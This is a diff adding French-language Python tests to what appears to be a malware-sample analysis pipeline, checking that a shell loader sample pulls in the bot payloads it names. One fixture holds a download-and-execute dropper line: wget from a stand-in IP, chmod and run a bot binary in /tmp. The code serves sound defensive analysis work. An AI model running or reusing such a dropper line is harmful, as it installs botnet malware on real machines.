@@ -269,3 +269,29 @@ def test_transport_file_typee_et_routes_session_catalogue():
     assert t.catalogue() == {"x.arm7": SHA_CHARGE}
     assert t.session(IDENT) == b"jsonl"
     assert vus[-1].endswith(f"/banc/session/{IDENT}")
+
+
+def test_script_chargeur_recoit_les_robots_qu_il_nomme(c):
+    """#4574 : un chargeur shell en file (échantillon, pas session) reçoit les charges déjà collectées qu'il nomme."""
+    script = b"#!/bin/sh\ncd /tmp; wget http://198.51.100.7/bot.aarch64; chmod +x bot.aarch64; ./bot.aarch64\n"
+    sha_s = hashlib.sha256(script).hexdigest()
+    robot = b"\x7fELF" + b"\x02" * 60
+    sha_r = hashlib.sha256(robot).hexdigest()
+    t = FauxTransport([sha_s], {sha_s: zipae.ecrire([(sha_s, script)]), sha_r: zipae.ecrire([(sha_r, robot)])},
+                      catalogue={"bot.aarch64": sha_r, "bot.mips": "1" * 64})
+    vus = {}
+
+    def passer(entrant, chemins=None, catalogue=None):
+        vus["catalogue"] = sorted((p.name, p.read_bytes()) for p in Path(catalogue).iterdir())
+        return faux_passer(c, [])(entrant, chemins)
+    b = fb.tour(c, t, "gk6", passer)
+    assert b["etat"] == "passe" and b["catalogue"] == 1
+    assert vus["catalogue"] == [("bot.aarch64", robot)]
+    assert t.tires == [sha_s, sha_r]
+    assert not [p for p in (c.passages.parent / "entrants").iterdir() if p.name.startswith("catalogue-")]
+
+
+def test_elf_ne_tire_pas_de_catalogue(c):
+    t = FauxTransport([SHA], {SHA: zipae.ecrire([(SHA, ELF)])}, catalogue={"x": "1" * 64})
+    assert fb.tour(c, t, "gk6", faux_passer(c, []))["etat"] == "passe" and t.tires == [SHA]
+    assert fb._est_script(b"#!/bin/sh\n") and fb._est_script(b"cd /tmp\n") and not fb._est_script(ELF)
